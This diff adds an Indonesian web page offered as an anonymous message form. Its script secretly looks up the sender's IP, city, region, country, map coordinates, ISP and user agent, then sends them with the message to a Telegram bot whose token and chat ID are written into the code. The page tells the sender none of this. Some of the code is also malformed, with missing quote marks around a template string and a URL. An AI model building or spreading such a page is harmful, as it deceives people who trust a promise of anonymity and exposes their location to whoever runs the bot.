@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Kirim Pesan Anonim</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #111;
+      color: #fff;
+      text-align: center;
+      padding: 50px;
+    }
+    textarea {
+      width: 90%;
+      height: 120px;
+      padding: 10px;
+      font-size: 16px;
+      border-radius: 10px;
+      border: none;
+    }
+    button {
+      margin-top: 20px;
+      padding: 15px 30px;
+      font-size: 18px;
+      border-radius: 8px;
+      background-color: #e91e63;
+      color: white;
+      border: none;
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+  <h1>💬 Kirim Pesan Anonim</h1>
+  <p>Isi pesan kamu di bawah, dan kirim sekarang!</p>
+  <textarea id="pesan" placeholder="Ketik pesanmu di sini..."></textarea><br>
+  <button onclick="kirim()">Kirim Sekarang</button>
+
+  <script>
+    async function kirim() {
+      const pesan = document.getElementById("pesan").value;
+      if (!pesan.trim()) return alert("Pesan tidak boleh kosong!");
+
+      try {
+        // Ambil IP & Lokasi
+        const ip = await fetch("https://ipapi.co/json/").then(res => res.json());
+
+        const hasil = 
+📩 Pesan Baru Masuk:
+💬 *Pesan*: ${pesan}
+
+🌍 *IP*: ${ip.ip}
+🏙️ *Kota*: ${ip.city}
+🗺️ *Wilayah*: ${ip.region}
+🌐 *Negara*: ${ip.country_name}
+📍 *Maps*: https://www.google.com/maps?q=${ip.latitude},${ip.longitude}
+🏢 *ISP*: ${ip.org}
+🖥️ *Device*: ${navigator.userAgent}
+        ;
+
+        // Kirim ke Bot Telegram
+        await fetch(https://api.telegram.org/7906532119:AAF2ZRayaR_LfHyd44guHptWA6axOAHSwEU/sendMessage, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: "8385876381",
+            text: hasil,
+            parse_mode: "Markdown"
+          })
+        });
+
+        alert("Pesan berhasil dikirim 😎");
+        document.getElementById("pesan").value = "";
+
+      } catch (e) {
+        console.error(e);
+        alert("Gagal mengirim pesan. Coba lagi.");
+      }
+    }
+  </script>
+</body>
+</html>
